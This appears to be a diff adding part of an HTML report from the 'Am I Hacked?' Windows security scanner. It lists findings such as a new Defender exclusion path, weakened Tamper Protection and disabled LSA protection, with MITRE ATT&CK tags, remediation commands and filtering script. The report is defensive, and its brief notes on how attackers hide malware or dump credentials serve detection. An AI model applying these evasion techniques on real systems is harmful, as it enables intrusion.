+  &quot;TaskName&quot;: &quot;UpdateCheck&quot;
+}</pre>
+                </div>
+                        <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-BASE-NEW-TASK</code> &middot; key <code>\Microsoft\Windows\UpdateCheck</code></div>
+                    </div>
+                </div>                <div class="finding finding-warning" data-severity="warning" data-search="new defender exclusion (path): c:\users\public\libraries aih-base-new-exclusion path|c:\users\public\libraries baseline">
+                    <div class="finding-header">
+                        <span class="sev-indicator sev-warning"></span>
+                        <span class="finding-severity">WARNING</span>
+                        <span class="finding-title">New Defender Exclusion (Path): C:\Users\Public\Libraries</span>
+                        
+                        <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1562/001/' target='_blank' rel='noopener'>T1562.001</a></span>
+                    </div>
+                    <div class="finding-body">
+                        <p>Defender exclusion 'C:\Users\Public\Libraries' (Path) was not present in the baseline from 2026-11-15 09:12:00 -05:00. Attackers add exclusions to hide malware from scanning.</p>
+                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> If you didn't add it, remove it: <code class="ps-cmd" onclick="copyCmd(this)">Remove-MpPreference -ExclusionPath 'C:\Users\Public\Libraries'</code></div>
+                                        <div class="finding-details">
+                    <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
+                    <pre class="details-content" style="display:none;">{
+  &quot;Value&quot;: &quot;C:\\Users\\Public\\Libraries&quot;,
+  &quot;BaselineDate&quot;: &quot;2026-11-15T09:12:00.0000000-05:00&quot;,
+  &quot;ExclusionType&quot;: &quot;Path&quot;
+}</pre>
+                </div>
+                        <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-BASE-NEW-EXCLUSION</code> &middot; key <code>Path|C:\Users\Public\Libraries</code></div>
+                    </div>
+                </div>            </div>
+        </div>        <div class="category-section">
+            <div class="category-header" onclick="toggleCategory(this)">
+                <div class="category-title">
+                    <h2>Defense Evasion &amp; Anti-Forensics</h2>
+                    <div class="category-badges">
+                        
+                        <span class='badge badge-warning'>1 WARNING</span>
+                        
+                    </div>
+                </div>
+                <span class="toggle-icon">&#x25BC;</span>
+            </div>
+            <div class="category-body">                <div class="finding finding-warning" data-severity="warning" data-search="tamper protection not fully enabled aih-de-tamper-protection  defenseevasion">
+                    <div class="finding-header">
+                        <span class="sev-indicator sev-warning"></span>
+                        <span class="finding-severity">WARNING</span>
+                        <span class="finding-title">Tamper Protection Not Fully Enabled</span>
+                        
+                        <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1562/001/' target='_blank' rel='noopener'>T1562.001</a></span>
+                    </div>
+                    <div class="finding-body">
+                        <p>Windows Defender Tamper Protection is not in the expected state (Value: 4, Expected: 5). This makes it easier for malware to disable Defender.</p>
+                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> Enable Tamper Protection through Windows Security &gt; Virus & threat protection settings.</div>
+                        
+                        <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-DE-TAMPER-PROTECTION</code></div>
+                    </div>
+                </div>            </div>
+        </div>        <div class="category-section">
+            <div class="category-header" onclick="toggleCategory(this)">
+                <div class="category-title">
+                    <h2>File System Red Flags</h2>
+                    <div class="category-badges">
+                        
+                        <span class='badge badge-warning'>1 WARNING</span>
+                        <span class='badge badge-info'>1 INFO</span>
+                    </div>
+                </div>
+                <span class="toggle-icon">&#x25BC;</span>
+            </div>
+            <div class="category-body">                <div class="finding finding-warning" data-severity="warning" data-search="defender exclusion (path): c:\users\public\libraries aih-fs-defender-exclusion-path c:\users\public\libraries filesystem">
+                    <div class="finding-header">
+                        <span class="sev-indicator sev-warning"></span>
+                        <span class="finding-severity">WARNING</span>
+                        <span class="finding-title">Defender Exclusion (Path): C:\Users\Public\Libraries</span>
+                        
+                        <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1562/001/' target='_blank' rel='noopener'>T1562.001</a></span>
+                    </div>
+                    <div class="finding-body">
+                        <p>Windows Defender is configured to exclude path 'C:\Users\Public\Libraries' from scanning. Attackers commonly add exclusions to hide malware.</p>
+                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> If you didn't add this exclusion, remove it: <code class="ps-cmd" onclick="copyCmd(this)">Remove-MpPreference -ExclusionPath 'C:\Users\Public\Libraries'</code></div>
+                                        <div class="finding-details">
+                    <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
+                    <pre class="details-content" style="display:none;">{
+  &quot;ExclusionType&quot;: &quot;Path&quot;,
+  &quot;Value&quot;: &quot;C:\\Users\\Public\\Libraries&quot;
+}</pre>
+                </div>
+                        <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-FS-DEFENDER-EXCLUSION-PATH</code> &middot; key <code>C:\Users\Public\Libraries</code></div>
+                    </div>
+                </div>                <div class="finding finding-info" data-severity="info" data-search="autorun entry: onedrive aih-fs-autorun hkcu:\software\microsoft\windows\currentversion\run\onedrive filesystem">
+                    <div class="finding-header">
+                        <span class="sev-indicator sev-info"></span>
+                        <span class="finding-severity">INFO</span>
+                        <span class="finding-title">Autorun Entry: OneDrive</span>
+                        
+                        <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1547/001/' target='_blank' rel='noopener'>T1547.001</a></span>
+                    </div>
+                    <div class="finding-body">
+                        <p>Autorun at 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run': 'OneDrive' = '"C:\Users\REDACTED-USER\AppData\Local\Microsoft\OneDrive\OneDrive.exe" /background'</p>
+                        
+                                        <div class="finding-details">
+                    <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
+                    <pre class="details-content" style="display:none;">{
+  &quot;Value&quot;: &quot;\&quot;C:\\Users\\REDACTED-USER\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe\&quot; /background&quot;,
+  &quot;RegistryKey&quot;: &quot;HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run&quot;,
+  &quot;EntryName&quot;: &quot;OneDrive&quot;
+}</pre>
+                </div>
+                        <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-FS-AUTORUN</code> &middot; key <code>HKCU:\Software\Microsoft\Windows\CurrentVersion\Run\OneDrive</code></div>
+                    </div>
+                </div>            </div>
+        </div>        <div class="category-section">
+            <div class="category-header" onclick="toggleCategory(this)">
+                <div class="category-title">
+                    <h2>Account &amp; Authentication</h2>
+                    <div class="category-badges">
+                        
+                        
+                        <span class='badge badge-info'>2 INFO</span>
+                    </div>
+                </div>
+                <span class="toggle-icon">&#x25BC;</span>
+            </div>
+            <div class="category-body">                <div class="finding finding-info" data-severity="info" data-search="admin group: 2 members aih-acct-admin-group  account">
+                    <div class="finding-header">
+                        <span class="sev-indicator sev-info"></span>
+                        <span class="finding-severity">INFO</span>
+                        <span class="finding-title">Admin Group: 2 members</span>
+                        
+                        
+                    </div>
+                    <div class="finding-body">
+                        <p>Local Administrators group contains 2 member(s): REDACTED-PC\Administrator, REDACTED-PC\REDACTED-USER</p>
+                        
+                                        <div class="finding-details">
+                    <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
+                    <pre class="details-content" style="display:none;">{
+  &quot;Members&quot;: [
+    &quot;REDACTED-PC\\Administrator&quot;,
+    &quot;REDACTED-PC\\REDACTED-USER&quot;
+  ]
+}</pre>
+                </div>
+                        <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-ACCT-ADMIN-GROUP</code></div>
+                    </div>
+                </div>                <div class="finding finding-info" data-severity="info" data-search="lsa protection not enabled aih-acct-lsa-protection  account">
+                    <div class="finding-header">
+                        <span class="sev-indicator sev-info"></span>
+                        <span class="finding-severity">INFO</span>
+                        <span class="finding-title">LSA Protection Not Enabled</span>
+                        
+                        <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1003/001/' target='_blank' rel='noopener'>T1003.001</a></span>
+                    </div>
+                    <div class="finding-body">
+                        <p>LSASS process protection (RunAsPPL) is not enabled. This makes it easier for attackers to dump credentials from memory.</p>
+                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> Enable LSA Protection: Set registry HKLM\SYSTEM\CurrentControlSet\Control\Lsa\RunAsPPL to 1 and reboot.</div>
+                        
+                        <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-ACCT-LSA-PROTECTION</code></div>
+                    </div>
+                </div>            </div>
+        </div>
+
+        <div class="report-footer">
+            <p><strong>Am I Hacked?</strong> v0.7.0 &mdash; 2026-12-16 21:40:48</p>
+            <p>This report is a point-in-time assessment. It does not guarantee security.</p>
+            <p style="margin-top:0.5rem;"><a href="https://github.com/TMHSDigital/Am-I-Hacked">github.com/TMHSDigital/Am-I-Hacked</a></p>
+        </div>
+    </div>
+
+    <div class="toast" id="copyToast">Copied to clipboard</div>
+
+    <script>
+        function toggleCategory(header) {
+            header.classList.toggle('collapsed');
+            const body = header.nextElementSibling;
+            body.style.display = body.style.display === 'none' ? 'block' : 'none';
+        }
+
+        function toggleDetails(btn) {
+            const pre = btn.nextElementSibling;
+            if (pre.style.display === 'none') {
+                pre.style.display = 'block';
+                btn.textContent = 'Hide Technical Details';
+            } else {
+                pre.style.display = 'none';
+                btn.textContent = 'Show Technical Details';
+            }
+        }
+
+        var currentLevel = 'all';
+        function filterFindings(btn, level) {
+            document.querySelectorAll('.filter-btn').forEach(b => b.classList.remove('active'));
+            btn.classList.add('active');
+            currentLevel = level;
+            applyFilters();
+        }
+
+        // Severity button and search box combine: a finding shows when it matches both
+        function applyFilters() {
+            var box = document.getElementById('finding-search');
+            var terms = (box ? box.value : '').toLowerCase().split(/\s+/).filter(t => t);
+            document.querySelectorAll('.finding').forEach(f => {
+                var levelOk = (currentLevel === 'all' || f.dataset.severity === currentLevel);
+                var text = f.dataset.search || '';
+                var searchOk = terms.every(t => text.indexOf(t) !== -1);
+                f.style.display = (levelOk && searchOk) ? 'block' : 'none';
+            });
+        }
+
+        function toggleTerminalMode(btn) {
+            document.body.classList.toggle('terminal-mode');
+            btn.classList.toggle('active');
+        }
+
+        function expandAll() {
+            document.querySelectorAll('.category-header').forEach(h => {
+                h.classList.remove('collapsed');
+                const body = h.nextElementSibling;
+                if (body) body.style.display = 'block';
+            });
+            document.querySelectorAll('.details-content').forEach(d => {
+                d.style.display = 'block';
+                const btn = d.previousElementSibling;
+                if (btn) btn.textContent = 'Hide Technical Details';
+            });
+        }
+
+        function collapseAll() {
+            document.querySelectorAll('.category-header').forEach(h => {
+                h.classList.add('collapsed');
+                const body = h.nextElementSibling;
+                if (body) body.style.display = 'none';
+            });
+        }
+
+        function copyCmd(el) {
+            const text = el.textContent.replace(/ [\^]$/, '').replace(/ ok$/, '');
+            navigator.clipboard.writeText(text).then(() => {
+                el.classList.add('copied');
+                showToast('Copied to clipboard');
+                setTimeout(() => el.classList.remove('copied'), 2000);
+            }).catch(() => {
+                const ta = document.createElement('textarea');
+                ta.value = text;
+                document.body.appendChild(ta);
+                ta.select();
+                document.execCommand('copy');
+                document.body.removeChild(ta);
+                el.classList.add('copied');
+                showToast('Copied to clipboard');
+                setTimeout(() => el.classList.remove('copied'), 2000);
+            });
+        }
+
+        function showToast(msg) {
+            const t = document.getElementById('copyToast');
+            t.textContent = msg;
+            t.classList.add('show');
+            setTimeout(() => t.classList.remove('show'), 2000);
+        }
+
+        document.addEventListener('DOMContentLoaded', () => {
+            document.querySelectorAll('.category-section').forEach(s => {
+                const hasCrit = s.querySelector('.finding-critical');
+                const hasWarn = s.querySelector('.finding-warning');
+                if (!hasCrit && !hasWarn) {
+                    const header = s.querySelector('.category-header');
+                    if (header) {
+                        header.classList.add('collapsed');
+                        const body = header.nextElementSibling;
+                        if (body) body.style.display = 'none';
+                    }
+                }
+            });
+
+            const ring = document.querySelector('.score-ring-fill');
+            if (ring) {
+                const target = ring.dataset.target;
+                setTimeout(() => { ring.style.strokeDashoffset = target; }, 200);
+            }
+        });
+    </script>
+</body>
+</html>
